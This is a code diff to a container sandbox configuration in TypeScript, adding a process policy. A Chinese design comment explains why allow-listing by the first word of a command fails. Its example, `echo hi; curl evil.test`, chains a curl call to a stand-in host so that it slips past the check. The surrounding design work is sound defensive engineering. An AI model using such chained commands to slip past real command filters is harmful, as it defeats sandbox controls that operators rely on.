@@ -71,6 +71,48 @@ export interface MountRule {
   note?: string;
 }
 
+/**
+ * 进程策略 —— 与 WorkBuddy `white_process` 的对应关系，以及为什么不同。
+ *
+ * ## WorkBuddy 怎么做
+ *
+ * `white_process` 列 8 个浏览器可执行文件，靠 native 层（Darwin 上应是
+ * EndpointSecurity / 签名校验一类设施）在 exec 时裁决。
+ *
+ * ## 容器里做不到同一件事（实测结论）
+ *
+ * 我试过三条路，全部失败或不可靠：
+ *   1. **wrapper 检查首词**：`cmd="echo hi; curl evil.test"` 首词是
+ *      `echo`（在白名单内），后面的 curl 直接混过去 —— 复合命令绕过。
+ *      改成解析整条命令又会被引号、变量、`$(...)`、`eval` 玩坏。
+ *   2. **seccomp 过滤 execve**：SCMP_CMP 只能比较 syscall 参数的**数值**，
+ *      无法比较指针指向的字符串，所以 filter 不了"执行哪个程序"。
+ *   3. **noexec 挂载**：只作用于挂载点，管不到 rootfs 里的 /bin/sh。
+ *
+ * ## 所以这里只做能真正强制的部分
+ *
+ * 容器里"不装即不可用"是内核级事实：镜像里没有 curl，就没有任何办法
+ * 发起 curl。因此进程策略做成**可用性声明 + 校验**：
+ *   · `allowed`：声明这个会话预期要用的程序
+ *   · 执行前用 `command -v` 实测哪些**不在**镜像里，如实告知
+ *   · `denied`：声明"不该出现"的程序；若镜像里真有，**拒绝执行并说明**
+ *     —— 这一条是能强制的（不是拦调用，是拒绝在一个具备该能力的
+ *     环境里跑），语义清楚、不夸大。
+ *
+ * 归根结底：这是**环境裁剪**，不是**调用拦截**。界面和文档都不能写成
+ * "已禁止运行 xxx"，那会是假的。
+ */
+export interface ProcessPolicy {
+  /** 是否启用进程策略。 */
+  enabled: boolean;
+  /** 预期要用的程序（缺失时告警，不阻断）。 */
+  allowed: string[];
+  /** 不应出现在镜像里的程序（存在则拒绝执行 —— 环境裁剪，可强制）。 */
+  denied: string[];
+}
+
+export const DEFAULT_PROCESS_POLICY: ProcessPolicy = { enabled: false, allowed: [], denied: [] };
+
 export interface SandboxConfig {
   mode: SandboxMode;
   /** 容器镜像（需自带 shell；node:22-alpine 有 node/npm/sh，无 bash/git）。 */
@@ -93,6 +135,8 @@ export interface SandboxConfig {
    * **按最小权限**挂进来：给读就不给写，给写就不顺带给删。
    */
   mounts: MountRule[];
+  /** 进程策略（环境裁剪，见 ProcessPolicy 注释里的边界说明）。 */
+  process: ProcessPolicy;
   /** 内存上限（MB）。 */
   memoryMB: number;
   /** CPU 上限（核数，可为小数）。 */
@@ -117,6 +161,7 @@ export const DEFAULT_SANDBOX_CONFIG: SandboxConfig = {
   allowNetwork: false,
   egress: structuredClone(DEFAULT_EGRESS_POLICY),
   mounts: [],
+  process: structuredClone(DEFAULT_PROCESS_POLICY),
   memoryMB: 1024,
   cpus: 2,
   pidsLimit: 256,
